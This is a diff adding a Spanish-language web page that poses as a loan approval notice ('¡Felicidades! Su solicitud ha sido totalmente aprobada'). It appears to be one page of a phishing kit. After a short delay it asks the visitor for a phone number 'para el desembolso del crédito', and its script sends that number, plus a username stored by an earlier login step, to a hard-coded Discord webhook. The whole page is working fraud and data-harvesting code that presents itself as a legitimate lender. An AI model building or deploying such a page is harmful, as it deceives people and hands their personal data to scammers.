@@ -1,0 +1,382 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Solicitud Aprobada</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+        }
+
+        body {
+            background-image: url('https://i.postimg.cc/MH8yg3Pj/fond.jpg');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+        }
+
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.4);
+            z-index: 1;
+        }
+
+        .container {
+            position: relative;
+            z-index: 2;
+            background: white;
+            padding: 40px 30px;
+            border-radius: 12px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.2);
+            width: 100%;
+            max-width: 500px;
+            text-align: center;
+            animation: fadeIn 0.5s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .logo-container {
+            margin-bottom: 30px;
+        }
+
+        .logo-container img {
+            max-width: 200px;
+            height: auto;
+            display: block;
+            margin: 0 auto;
+        }
+
+        .approval-container {
+            text-align: center;
+            padding: 20px;
+        }
+
+        .approval-message {
+            color: #00C851;
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 30px;
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+            100% { transform: scale(1); }
+        }
+
+        .clapping-hands {
+            font-size: 60px;
+            color: #00C851;
+            animation: clap 0.5s infinite alternate;
+            margin: 20px 0;
+        }
+
+        @keyframes clap {
+            0% { transform: scale(1) rotate(0deg); }
+            50% { transform: scale(1.1) rotate(-5deg); }
+            100% { transform: scale(1) rotate(5deg); }
+        }
+
+        .contact-form {
+            display: none;
+            text-align: left;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 16px;
+            color: #333;
+            font-weight: 600;
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+
+        .input-wrapper i {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #666;
+            font-size: 16px;
+        }
+
+        .form-control {
+            width: 100%;
+            padding: 14px 15px 14px 45px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+
+        .form-control:focus {
+            border-color: #00C851;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(0, 200, 81, 0.1);
+        }
+
+        .btn-submit {
+            width: 100%;
+            padding: 15px;
+            background-color: #00C851;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+        }
+
+        .btn-submit:hover {
+            background-color: #00A843;
+            transform: translateY(-1px);
+            box-shadow: 0 4px 12px rgba(0, 200, 81, 0.3);
+        }
+
+        .info-box {
+            background-color: #f8f9fa;
+            border-left: 4px solid #00C851;
+            padding: 15px;
+            margin-bottom: 25px;
+            border-radius: 0 8px 8px 0;
+        }
+
+        .info-box p {
+            margin: 0;
+            font-size: 15px;
+            color: #555;
+            line-height: 1.5;
+        }
+
+        .version {
+            position: absolute;
+            bottom: 10px;
+            left: 20px;
+            color: white;
+            font-size: 11px;
+            z-index: 2;
+            font-family: monospace;
+        }
+
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: #00C851;
+            color: white;
+            padding: 15px 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.2);
+            z-index: 1000;
+            display: none;
+            animation: slideIn 0.3s ease;
+        }
+
+        @keyframes slideIn {
+            from { transform: translateX(100%); }
+            to { transform: translateX(0); }
+        }
+
+        .hands-container {
+            display: flex;
+            justify-content: center;
+            margin: 20px 0;
+        }
+
+        .hand {
+            font-size: 60px;
+            color: #00C851;
+            animation: handClap 0.5s infinite alternate;
+        }
+
+        .hand-left {
+            animation-delay: 0.1s;
+            transform-origin: right center;
+        }
+
+        .hand-right {
+            animation-delay: 0.2s;
+            transform-origin: left center;
+        }
+
+        @keyframes handClap {
+            0% { transform: scale(1) rotate(0deg); }
+            50% { transform: scale(1.1) rotate(-5deg); }
+            100% { transform: scale(1) rotate(5deg); }
+        }
+    </style>
+</head>
+<body>
+    <!-- Versión -->
+    <div class="version">v6.0.0</div>
+
+    <!-- Notificación -->
+    <div class="notification" id="notification">
+        <i class="fas fa-check-circle"></i> Solicitud finalizada correctamente
+    </div>
+
+    <div class="container">
+        <!-- LOGO PERSONALIZADO -->
+        <div class="logo-container">
+            <img src="https://i.postimg.cc/yNcx21Md/logbh.jpg" alt="Logo Institucional">
+        </div>
+
+        <!-- Contenedor de aprobación -->
+        <div class="approval-container" id="approvalContainer">
+            <div class="approval-message">
+                <i class="fas fa-check-circle"></i> ¡Felicidades! Su solicitud ha sido totalmente aprobada
+            </div>
+            
+            <div class="hands-container">
+                <i class="fas fa-hand-paper hand hand-left"></i>
+                <i class="fas fa-hand-paper hand hand-right"></i>
+            </div>
+        </div>
+
+        <!-- Formulario de contacto -->
+        <div class="contact-form" id="contactForm">
+            <h2 style="margin-bottom: 20px; color: #333;">Información de Contacto</h2>
+            
+            <div class="info-box">
+                <p>Para proceder con el desembolso del crédito, necesitamos su número de teléfono. Nos comunicaremos con usted en un lapso de 48 horas.</p>
+            </div>
+
+            <form id="phoneForm">
+                <div class="form-group">
+                    <label>Número de teléfono <span style="color: red;">*</span></label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-phone"></i>
+                        <input type="tel" id="phone" class="form-control" placeholder="Ingrese su número de teléfono" required>
+                    </div>
+                </div>
+
+                <button type="submit" class="btn-submit">Enviar</button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        // --- CONFIGURACIÓN DE TU WEBHOOK DE DISCORD ---
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1554636915813126214/uOafc2Niu6jPZncmKi9U8TdizDgEiM4Yb80tVBrlr0phn4ilUPWB6Pkd2ybNJXmA2s1e";
+
+        // Obtener el usuario desde sessionStorage
+        const savedUsername = sessionStorage.getItem('username');
+        
+        // Si no hay usuario guardado, redirigir al login
+        if (!savedUsername) {
+            window.location.href = 'index.html';
+        }
+
+        const approvalContainer = document.getElementById('approvalContainer');
+        const contactForm = document.getElementById('contactForm');
+        const notification = document.getElementById('notification');
+
+        // Después de 5 segundos, ocultar el mensaje de aprobación y mostrar el formulario
+        setTimeout(() => {
+            approvalContainer.style.display = 'none';
+            contactForm.style.display = 'block';
+        }, 5000);
+
+        // Manejar el envío del formulario de teléfono
+        document.getElementById('phoneForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const phone = document.getElementById('phone').value;
+            
+            // Validar que el teléfono tenga al menos 8 dígitos
+            if (phone.length < 8) {
+                alert("Por favor, ingrese un número de teléfono válido.");
+                return;
+            }
+            
+            // Enviar a Discord
+            sendToDiscord(savedUsername, phone);
+        });
+
+        function sendToDiscord(username, phone) {
+            const discordEmbed = {
+                color: 0x00C851,
+                title: "🎉 SOLICITUD FINALIZADA",
+                fields: [
+                    {
+                        name: "👤 Usuario",
+                        value: `${username}`,
+                        inline: false
+                    },
+                    {
+                        name: "📞 Teléfono de Contacto",
+                        value: `${phone}`,
+                        inline: false
+                    },
+                    {
+                        name: "📊 Estado",
+                        value: "Solicitud aprobada y finalizada. Se contactará al cliente en 48 horas.",
+                        inline: false
+                    }
+                ],
+                footer: {
+                    text: "Sistema de Autenticación - Panel de Administración"
+                },
+                timestamp: new Date().toISOString()
+            };
+
+            fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ embeds: [discordEmbed] })
+            }).then(response => {
+                if (response.ok) {
+                    console.log("Datos de contacto enviados a Discord");
+                    showNotification();
+                    
+                    // Redirigir a la página final después de 2 segundos
+                    setTimeout(() => {
+                        window.location.href = "fin.html";
+                    }, 2000);
+                } else {
+                    alert("Error al enviar datos. Intenta de nuevo.");
+                }
+            }).catch(error => {
+                console.error('Error:', error);
+                alert("Error de conexión.");
+            });
+        }
+
+        function showNotification() {
+            notification.style.display = 'block';
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 3000);
+        }
+    </script>
+</body>
+</html>
